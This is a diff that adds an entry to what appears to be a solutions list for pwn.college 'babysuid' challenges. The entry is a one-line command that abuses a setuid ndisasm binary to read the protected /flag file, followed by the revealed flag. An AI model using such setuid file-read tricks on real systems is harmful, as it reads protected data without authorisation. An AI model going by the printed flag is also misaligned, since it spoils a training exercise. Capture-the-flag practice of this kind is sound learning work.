@@ -1,4 +1,13 @@
 <details>
+  <summary><b>ndisasm</b></summary>
+
+```bash
+/babysuid_ndisasm /flag | cut -d ' ' -f 3 | tr -d '\n' | python2 -c 'print raw_input().decode("hex")'
+# pwn_college{6e2b53bfbcdb7e523ba36f17696dbac117500835}
+```
+</details>
+
+<details>
   <summary><b>nc.traditional</b></summary>
 
 ```bash
